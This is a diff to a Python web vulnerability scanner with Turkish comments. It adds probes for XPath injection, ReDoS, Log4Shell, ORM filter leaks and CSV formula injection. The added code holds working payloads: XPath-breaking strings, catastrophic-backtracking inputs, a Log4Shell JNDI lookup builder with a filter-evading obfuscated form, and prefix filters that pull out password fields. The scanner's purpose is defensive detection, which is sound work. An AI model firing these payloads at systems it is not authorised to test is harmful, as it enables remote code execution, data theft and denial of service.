@@ -10,6 +10,12 @@ Sunucu tarafı enjeksiyon sınıfları (Madde 6 — eksik açık sınıfları):
                                 nesneye deserializer hatası (format-özgü imza)
   * PHP Type Juggling         — giriş formunda gevşek karşılaştırma (dizi/boolean/0)
                                 ile kimlik doğrulama atlama
+  * XPath Injection           — XPath motoruna özgü hata sınıfı (tabanda yok)
+  * ReDoS                     — süre girdi boyuyla katlanır; küçük boydan güvenli büyüme
+  * Log4Shell                 — başlık/parametre/form alanında jetonlu ``${jndi:}``; kanıt
+                                yalnız OAST etkileşimi (finalize OAST fazı adlandırır)
+  * ORM filtre sızıntısı      — ``password__startswith`` vb. filtre hassas alana göre süzüyor
+  * CSV/formül enjeksiyonu    — dışa aktarılan CSV'de nötrleştirilmemiş formül hücresi
 
 Tasarım (SOLID):
   * ``InjectionProbe`` (ABC) — bir sınıfın yüklerini ve KARAR kuralını taşır. Yeni
@@ -45,7 +51,7 @@ from urllib.parse import parse_qsl, urlparse
 
 import requests as _requests
 
-from .base import BaseScanner
+from .base import BaseScanner, response_seconds
 from websecure.core.concurrency import ContextThreadPoolExecutor
 from websecure.core.utils.helpers import strip_reflections
 
@@ -197,9 +203,234 @@ class ELInjectionProbe(InjectionProbe):
         )
 
 
+class XPathInjectionProbe(InjectionProbe):
+    """XPath sorgusuna giden girdi: tırnak/köşeli ayraç sorguyu bozar → XPath motoruna
+    ÖZGÜ hata sınıfı. (SQLi tarayıcısındaki eski sürüm "gövde %30 büyüdü + durum
+    değişti" sezgisiyle Critical "Auth Bypass" veriyordu; o sezgi her dinamik sayfada
+    tutuyordu.) SQL hata metinleri burada kanıt sayılmaz — SQLi ayrı fazdır."""
+    family = "xpath"
+    vuln_type = "XPath Injection"
+    proof_severity = "High"
+    proof_re = _rx(r"javax\.xml\.xpath\.XPath\w*Exception", r"XPathExpressionException",
+                   r"System\.Xml\.XPath\.XPathException", r"MS\.Internal\.Xml\.XPath",
+                   r"org\.apache\.xpath\.\w+", r"net\.sf\.saxon\.trans\.XPathException",
+                   r"lxml\.etree\.XPath(?:Eval|Syntax)Error", r"\bXPath(?:Eval|Syntax)Error\b",
+                   r"SimpleXMLElement::xpath\(\)", r"DOMXPath::(?:query|evaluate)\(\)",
+                   r"xmlXPathEval: evaluation failed", r"xmlXPathCompOpEval",
+                   r"Expression must evaluate to a node-set", r"Invalid XPath expression",
+                   r"XPST0003", r"XPDY0002")
+
+    def payloads(self) -> Sequence[ProbePayload]:
+        return (
+            ProbePayload("'", "single_quote"),
+            ProbePayload('"', "double_quote"),
+            ProbePayload("')]/wsv", "predicate_break"),
+            ProbePayload("wsv' and count(/*)=1 and 'a'='a", "xpath_func"),
+        )
+
+
 REFLECTED_PROBES: Tuple[InjectionProbe, ...] = (
-    XSLTInjectionProbe(), LDAPInjectionProbe(), ELInjectionProbe(),
+    XSLTInjectionProbe(), LDAPInjectionProbe(), ELInjectionProbe(), XPathInjectionProbe(),
 )
+
+
+# ═════════════════════════════════════════════════════════════════════════════
+# Log4Shell (CVE-2021-44228) — OAST jetonlu JNDI araması
+# ═════════════════════════════════════════════════════════════════════════════
+# Authorization/Cookie BİLEREK yok: kimlikli taramanın oturum başlığını ezerdi.
+LOG4J_HEADERS: Tuple[str, ...] = ("User-Agent", "Referer", "X-Forwarded-For", "X-Api-Version")
+
+
+def log4j_payload(token: str, domain: str, obfuscate: bool = False) -> str:
+    """``${jndi:ldap://<jeton>.<oast>/a}``; ``obfuscate`` → ``${lower:}`` ile basit
+    imza tabanlı filtreleri aşan biçim (Log4j yine çözer)."""
+    host = f"{token}.{domain.strip('.')}"
+    if obfuscate:
+        return "${${lower:j}ndi:${lower:l}dap://" + host + "/a}"
+    return "${jndi:ldap://" + host + "/a}"
+
+
+# ═════════════════════════════════════════════════════════════════════════════
+# ReDoS — GÜVENLİ büyüme testi
+# ═════════════════════════════════════════════════════════════════════════════
+class ReDoSProber:
+    """Felaket geri-izleme (catastrophic backtracking): süre girdi uzunluğuyla
+    KATLANARAK büyür. Eski test ``"a"*50 + "!"`` gönderiyordu — açık bir regex için
+    2^50 adım: sunucu iş parçacığı (Node'da TÜM site) fiilen sonsuza dek kilitlenir.
+
+    Burada boy küçükten büyür (14 → 28, 2'şer) ve sunucu süresi tabanı ``SLOW`` saniye
+    aştığı İLK boyda durulur; en kötü durumda sunucu birkaç saniye meşgul olur.
+    Kanıt: (1) yavaşlık tekrarlanır, (2) 2 karakter kısası belirgin biçimde hızlıdır
+    (katlanma), (3) aynı uzunlukta geri-izleme tetiklemeyen girdi hızlıdır."""
+
+    FAMILIES: Tuple[Tuple[str, str], ...] = (("a", "!"), ("1", "x"), ("a@", "!"))
+    # 2'şer karakter: dik (karakter başına ×2) bir desende bile bir adım en çok ×4 —
+    # eşik aşılınca durulduğundan sunucu en kötü birkaç saniye meşgul kalır.
+    SIZES: Tuple[int, ...] = (14, 16, 18, 20, 22, 24, 26, 28)
+    SLOW = 1.5          # taban üstü saniye — ilk aşan boyda DURULUR (daha büyüğü gönderilmez)
+    GROWTH = 2.0        # 2 karakter uzama ile taban-üstü sürenin en az bu kat artması
+
+    def probe(self, timed, make_url) -> Optional[Tuple[Verdict, str]]:
+        """``timed(url) -> sunucu süresi|None``; ``make_url(değer) -> url``."""
+        base_vals = [timed(make_url("wsv" + "b" * 20)) for _ in range(2)]
+        if any(v is None for v in base_vals):
+            return None
+        base = max(v for v in base_vals if v is not None)
+        for unit, tail in self.FAMILIES:
+            prev: Optional[float] = None
+            for n in self.SIZES:
+                payload = unit * (n // len(unit)) + tail
+                t = timed(make_url(payload))
+                if t is None:
+                    break
+                if t > base + self.SLOW:
+                    again = timed(make_url(payload))
+                    ctrl = timed(make_url("b" * len(payload)))
+                    grew = prev is not None and (t - base) >= self.GROWTH * max(prev - base, 0.05)
+                    if (again is not None and again > base + self.SLOW and grew
+                            and ctrl is not None and ctrl < base + self.SLOW / 3):
+                        return Verdict(
+                            "Medium", "high",
+                            f"Sunucu süresi uzunlukla katlandı: {n - 2} karakter {prev:.2f}s, "
+                            f"{n} karakter {t:.2f}s/{again:.2f}s (taban {base:.2f}s); aynı "
+                            f"uzunlukta normal girdi {ctrl:.2f}s — felaket geri-izleme",
+                            "ReDoS (Regular Expression Denial of Service)",
+                            {"input_length": len(payload)}), payload
+                    break
+                prev = t
+        return None
+
+
+# ═════════════════════════════════════════════════════════════════════════════
+# ORM filtre sızıntısı (Django / Ransack / Prisma / Strapi / where)
+# ═════════════════════════════════════════════════════════════════════════════
+_ORM_SENSITIVE = re.compile(r"pass(?:word|wd)?|hash|secret|token|otp|reset|api_?key|salt|pin\b",
+                            re.I)
+_LIST_KEYS = ("results", "data", "items", "rows", "records", "users", "list", "content",
+              "docs", "hits", "entries")
+
+
+def json_item_count(resp: Any) -> Optional[int]:
+    """JSON yanıttaki kayıt sayısı (dizi ya da yaygın sarmalayıcıdaki dizi)."""
+    if resp is None or not 200 <= _status(resp) < 300:
+        return None
+    try:
+        import json as _json
+        data = _json.loads(str(getattr(resp, "text", "") or ""))
+    except ValueError:
+        return None
+    if isinstance(data, list):
+        return len(data)
+    if isinstance(data, dict):
+        for k in _LIST_KEYS:
+            if isinstance(data.get(k), list):
+                return len(data[k])
+            inner = data.get(k)
+            if isinstance(inner, dict):
+                for k2 in _LIST_KEYS:
+                    if isinstance(inner.get(k2), list):
+                        return len(inner[k2])
+    return None
+
+
+def json_item_keys(resp: Any) -> List[str]:
+    try:
+        import json as _json
+        data = _json.loads(str(getattr(resp, "text", "") or ""))
+    except ValueError:
+        return []
+    items: Any = data
+    if isinstance(data, dict):
+        items = next((data[k] for k in _LIST_KEYS if isinstance(data.get(k), list)), [])
+    if isinstance(items, list) and items and isinstance(items[0], dict):
+        return [str(k) for k in items[0].keys()]
+    return []
+
+
+class ORMLeakProber:
+    """Filtre sözdizimi istemciye açıksa ``password__startswith=a`` gibi filtrelerle
+    gizli alan karakter karakter çıkarılabilir (yanıt yalnız sonuç SAYISINI gösterse
+    bile). Kanıt üçlüsü: boş önek tüm kayıtları, imkânsız önek HİÇBİRİNİ döndürür;
+    var olmayan alan adıyla aynı filtre yok sayılır (ya da 4xx) — yani sunucu GERÇEKTEN
+    o hassas alana göre süzüyor. Yalnız GET; veri değişmez."""
+
+    SYNTAXES: Tuple[Tuple[str, str], ...] = (
+        ("django", "{f}__startswith"),
+        ("ransack", "q[{f}_start]"),
+        ("prisma", "filter[{f}][startsWith]"),
+        ("strapi", "filters[{f}][$startsWith]"),
+        ("where", "where[{f}][startsWith]"),
+    )
+
+    @staticmethod
+    def fields(keys: Sequence[str]) -> List[str]:
+        named = [k for k in keys if _ORM_SENSITIVE.search(k)]
+        return list(dict.fromkeys(["password"] + named))[:3]
+
+    def probe(self, get, url: str, base_count: int,
+              keys: Sequence[str]) -> Optional[Tuple[Verdict, str]]:
+        """``get(url) -> yanıt``. ``base_count`` > 0 olmalı."""
+        from urllib.parse import urlencode
+        sep = "&" if "?" in url else "?"
+        impossible = "wsv" + secrets.token_hex(5)
+
+        def with_param(tmpl: str, field: str, value: str) -> str:
+            return url + sep + urlencode({tmpl.format(f=field): value})
+
+        for label, tmpl in self.SYNTAXES:
+            for field_name in self.fields(keys):
+                none = json_item_count(get(with_param(tmpl, field_name, impossible)))
+                if none != 0:
+                    continue                       # filtre yok sayıldı / desteklenmiyor
+                every = json_item_count(get(with_param(tmpl, field_name, "")))
+                if every != base_count:
+                    continue
+                ctrl_resp = get(with_param(tmpl, "wsvnofield" + secrets.token_hex(3), impossible))
+                ctrl = json_item_count(ctrl_resp)
+                if not (ctrl == base_count or 400 <= _status(ctrl_resp) < 500):
+                    continue                       # bilinmeyen alan da "hiç" → ayırt edilemez
+                payload = tmpl.format(f=field_name)
+                return Verdict(
+                    "High", "high",
+                    f"'{payload}' filtresi istemciye açık ({label} sözdizimi): boş önek "
+                    f"{every} kayıt, imkânsız önek 0 kayıt, var olmayan alan filtresi yok "
+                    f"sayıldı — '{field_name}' değeri önek denemeleriyle karakter karakter "
+                    "çıkarılabilir",
+                    "ORM Filter Leak (Sensitive Field Oracle)",
+                    {"syntax": label, "field": field_name}), payload
+        return None
+
+
+# ═════════════════════════════════════════════════════════════════════════════
+# CSV / formül enjeksiyonu — dışa aktarımda nötrleştirme yok mu?
+# ═════════════════════════════════════════════════════════════════════════════
+_EXPORT_URL = re.compile(r"export|download|\.csv\b|format=csv|\.xlsx?\b|report", re.I)
+_NUMERIC_CELL = re.compile(r"[+-]?[\d.,\s()]+%?")
+# =SUM(…), @SUM(…), +cmd|…, -2+3 … — yalnız "-" / "+" ile başlayan madde işareti/metin
+# ("- not", "-- ayraç") formül sayılmaz: ardından harf, "(" ya da "=@" gelmeli.
+_FORMULA_CELL = re.compile(r"(?:=.|@[A-Za-z(]|[+-][A-Za-z(=@])")
+
+
+def formula_cells(text: str, limit: int = 3) -> List[str]:
+    """CSV içinde formül olarak çalışacak hücreler (=, +, -, @, sekme, CR ile başlayan,
+    sayı/telefon olmayan). ``'=`` biçiminde kaçırılmış hücreler sayılmaz."""
+    import csv
+    import io
+    out: List[str] = []
+    try:
+        rows = csv.reader(io.StringIO(text[:200_000]))
+        for i, row in enumerate(rows):
+            if i > 500:
+                break
+            for cell in row:
+                c = (cell or "").strip(" ")
+                if _FORMULA_CELL.match(c) and not _NUMERIC_CELL.fullmatch(c):
+                    out.append(c[:80])
+                    if len(out) >= limit:
+                        return out
+    except csv.Error:
+        return out
+    return out
 
 
 # ═════════════════════════════════════════════════════════════════════════════
@@ -369,14 +600,25 @@ class ServerInjectionScanner(BaseScanner):
     MAX_PARAMS_PER_TARGET = 6
     MAX_FORMS = 12
     MAX_LOGIN_FORMS = 5
+    MAX_REDOS_UNITS = 6
+    MAX_LOG4J_URLS = 10
+    MAX_ORM_URLS = 12
+    MAX_CSV_URLS = 6
+
+    _API_PATH = re.compile(r"/api/|/v\d+/|/rest/|\.json\b", re.I)
 
     def __init__(self, session=None, results: Optional[Dict] = None, debug: bool = False,
                  probes: Optional[Sequence[InjectionProbe]] = None,
-                 timeout: float = 10.0, deadline: Optional[float] = None):
+                 timeout: float = 10.0, deadline: Optional[float] = None,
+                 oast_domain: Optional[str] = None):
         super().__init__(session=session, results=results, debug=debug)
         self.probes: Tuple[InjectionProbe, ...] = tuple(probes or REFLECTED_PROBES)
         self.deser = DeserializationProbe()
         self.juggler = TypeJugglingProber()
+        self.redos = ReDoSProber()
+        self.orm = ORMLeakProber()
+        self.oast_domain = (oast_domain or "").strip(".") or None
+        self.oob_tokens_sent = 0
         self.timeout = float(timeout)
         self.deadline = deadline
         self.requests_sent = 0
@@ -632,9 +874,119 @@ class ServerInjectionScanner(BaseScanner):
                                    "PHP Type Juggling (Type Confusion)", {"technique": label}),
                            action, secret, payload, f"login:{secret}", resp)
 
+    # ---- 5) ReDoS (sıralı — eşzamanlı yük zaman ölçümünü bozmasın) -----------
+    def _timed(self, url: str) -> Optional[float]:
+        t0 = time.monotonic()
+        resp = self._get(url)
+        if resp is None or _status(resp) == 0 or _status(resp) in _BLOCKED:
+            return None
+        return response_seconds(resp, time.monotonic() - t0)
+
+    def _redos_unit(self, url: str, param: str) -> None:
+        found = self.redos.probe(self._timed, lambda v: self.inject_param(url, param, v))
+        if found:
+            verdict, payload = found
+            self._emit(verdict, url, param, payload, f"query:{param}")
+
+    # ---- 6) Log4Shell (OAST jetonu; kanıt finalize OAST fazında) --------------
+    def _oob_token(self, url: str, param: str, payload_tmpl: str, obfuscate: bool) -> str:
+        from websecure.core.oast import new_oob_token, register_oob_token
+        token = new_oob_token("ws")
+        payload = log4j_payload(token, self.oast_domain or "", obfuscate=obfuscate)
+        register_oob_token(token, {
+            "type": "Log4Shell (CVE-2021-44228) — JNDI Lookup Injection",
+            "url": url, "param": param, "payload": payload,
+            "severity_strong": "Critical", "severity_dns": "High",
+            "tags": ["log4shell", "cve-2021-44228", "rce", payload_tmpl],
+        })
+        self.oob_tokens_sent += 1
+        return payload
+
+    def _log4j_unit(self, url: str) -> None:
+        """Bir uca iki istek: (1) her başlıkta ayrı jetonlu ``${jndi:…}``,
+        (2) her query parametresinde ayrı jetonlu ``${lower:}`` gizlenmiş biçim.
+        Yanıt hiçbir şey kanıtlamaz; jetonun DNS/LDAP etkileşimi gelirse finalize
+        OAST fazı bulguyu bu kayıtla (uç + başlık/parametre) adlandırır."""
+        headers = {h: self._oob_token(url, f"header:{h}", "header", False)
+                   for h in LOG4J_HEADERS}
+        self._get(url, headers=headers)
+        params = parse_qsl(urlparse(url).query, keep_blank_values=True)[: self.MAX_PARAMS_PER_TARGET]
+        if params and self._time_left():
+            from urllib.parse import urlencode
+            q = urlencode([(k, self._oob_token(url, k, "query", True)) for k, _v in params])
+            self._get(url.split("?", 1)[0] + "?" + q)
+
+    def _log4j_form(self, form: Dict[str, Any]) -> None:
+        action = str(form.get("action") or form.get("url") or "")
+        if not action.startswith(("http://", "https://")):
+            return
+        method = str(form.get("method") or "GET").upper()
+        inputs = [i for i in (form.get("inputs") or form.get("fields") or []) if isinstance(i, dict)]
+        data = self.form_base_data(inputs)
+        for i in inputs:
+            name = str(i.get("name") or "")
+            if name and str(i.get("type") or "").lower() in _TEXTUAL_INPUT | {"password"}:
+                data[name] = self._oob_token(action, name, "form", False)
+        self._count()
+        self.submit_form_variants(action, data, method, timeout=int(self.timeout), form=form)
+
+    # ---- 7) ORM filtre sızıntısı / 8) CSV dışa aktarım ------------------------
+    def _orm_unit(self, url: str) -> None:
+        base = self._get(url)
+        count = json_item_count(base)
+        if not count:
+            return
+        found = self.orm.probe(self._get, url, count, json_item_keys(base))
+        if found:
+            verdict, payload = found
+            self._emit(verdict, url, payload, payload, f"query:{payload}")
+
+    def _csv_unit(self, url: str) -> None:
+        resp = self._get(url)
+        if resp is None or _status(resp) != 200:
+            return
+        headers = getattr(resp, "headers", {}) or {}
+        ctype = str(headers.get("Content-Type", "")).lower()
+        disp = str(headers.get("Content-Disposition", "")).lower()
+        if not ("csv" in ctype or ".csv" in disp or urlparse(url).path.lower().endswith(".csv")):
+            return
+        cells = formula_cells(str(getattr(resp, "text", "") or ""))
+        if cells:
+            self._emit(Verdict(
+                "Low", "medium",
+                f"CSV dışa aktarımında {len(cells)} hücre formül karakteriyle başlıyor ve "
+                f"nötrleştirilmemiş (ör. {cells[0]!r}). Kullanıcı girdisi bu dosyaya giriyorsa "
+                "tabloda açan kişinin bilgisayarında formül/komut çalıştırılabilir; girdinin "
+                "kimden geldiğini elle doğrulayın",
+                "CSV/Formula Injection (Unneutralized Export)",
+                {"needs_manual_verification": True, "cells": cells}), url, "", cells[0],
+                "export", resp)
+
     # ---- orkestrasyon ---------------------------------------------------------
+    def _extra_units(self, target: str, endpoints: List[str], collections: List[str],
+                     forms: List[Dict[str, Any]]) -> List[Tuple[str, Any]]:
+        units: List[Tuple[str, Any]] = []
+        pool = list(dict.fromkeys([u for u in [target, *endpoints, *collections] if u]))
+        if self.oast_domain:
+            seen_paths: set = set()
+            for u in pool:
+                path = u.split("?", 1)[0]
+                if path in seen_paths:
+                    continue
+                seen_paths.add(path)
+                units.append(("log4j", u))
+                if len(seen_paths) >= self.MAX_LOG4J_URLS:
+                    break
+            for f in forms[: self.MAX_FORMS]:
+                units.append(("log4j_form", f))
+        apis = sorted(pool, key=lambda u: 0 if self._API_PATH.search(u) else 1)
+        units += [("orm", u) for u in apis[: self.MAX_ORM_URLS]]
+        units += [("csv", u) for u in [u for u in pool if _EXPORT_URL.search(u)][: self.MAX_CSV_URLS]]
+        return units
+
     def run(self, target: str, **kwargs) -> List[Dict[str, Any]]:
         endpoints: List[str] = list(kwargs.get("endpoints") or [])
+        collections: List[str] = [u for u in (kwargs.get("collections") or []) if isinstance(u, str)]
         forms: List[Dict[str, Any]] = [f for f in (kwargs.get("forms") or []) if isinstance(f, dict)]
         if target and target not in endpoints:
             endpoints.insert(0, target)
@@ -655,14 +1007,22 @@ class ServerInjectionScanner(BaseScanner):
             for i in (f.get("inputs") or f.get("fields") or []))]
         for f in logins[: self.MAX_LOGIN_FORMS]:
             units.append(("login", f))
+        redos_units = [a for k, a in units if k == "query"][: self.MAX_REDOS_UNITS]
+        units += self._extra_units(target, endpoints, collections, forms)
+
+        handlers = {
+            "query": lambda a: self._query_unit(*a),
+            "form": self._form_unit,
+            "login": self._login_unit,
+            "log4j": self._log4j_unit,
+            "log4j_form": self._log4j_form,
+            "orm": self._orm_unit,
+            "csv": self._csv_unit,
+        }
 
         def _do(kind: str, arg: Any) -> None:
-            if kind == "query":
-                self._query_unit(*arg)
-            elif kind == "form":
-                self._form_unit(arg)
-            else:
-                self._login_unit(arg)
+            if self._time_left():
+                handlers[kind](arg)
 
         # ContextThreadPoolExecutor: işçi ACTIVE_PHASE'i devralır (aksi halde POST engellenir).
         with ContextThreadPoolExecutor(max_workers=max(1, min(self._max_workers, 6))) as exe:
@@ -672,18 +1032,31 @@ class ServerInjectionScanner(BaseScanner):
                     fut.result()
                 except Exception as exc:  # noqa: BLE001 — birim hatası taramayı düşürmesin
                     self.logger.debug(f"[{self.name}] birim hatası: {exc!r}")
+        for url, param in redos_units:
+            if not self._time_left():
+                break
+            try:
+                self._redos_unit(url, param)
+            except Exception as exc:  # noqa: BLE001 — birim hatası taramayı düşürmesin
+                self.logger.debug(f"[{self.name}] ReDoS birimi: {exc!r}")
         if target and self._time_left():
             self._cookie_unit(target)
         self.add("meta", {"stage": self.name, "units": len(units),
-                          "requests": self.requests_sent, "findings": len(self.findings)})
+                          "requests": self.requests_sent, "findings": len(self.findings),
+                          "oob_tokens": self.oob_tokens_sent,
+                          "log4j": "sent" if self.oast_domain else "skipped:no-oast"})
         return self.findings
 
 
 def run(url: str, session=None, results: Optional[Dict] = None, debug: bool = False,
         endpoints: Optional[List[str]] = None, forms: Optional[List[Dict]] = None,
-        timeout: float = 10.0, budget_seconds: Optional[float] = None, **_) -> List[Dict]:
+        timeout: float = 10.0, budget_seconds: Optional[float] = None,
+        collections: Optional[List[str]] = None, oast_domain: Optional[str] = None,
+        **_) -> List[Dict]:
     """Modül giriş noktası (faz runner'ı + benchmark ``run(url, session=…)`` uyumlu)."""
     deadline = time.monotonic() + float(budget_seconds) if budget_seconds else None
     scanner = ServerInjectionScanner(session=session, results=results, debug=debug,
-                                     timeout=timeout, deadline=deadline)
-    return scanner.run(url, endpoints=endpoints or [], forms=forms or [])
+                                     timeout=timeout, deadline=deadline,
+                                     oast_domain=oast_domain)
+    return scanner.run(url, endpoints=endpoints or [], forms=forms or [],
+                       collections=collections or [])
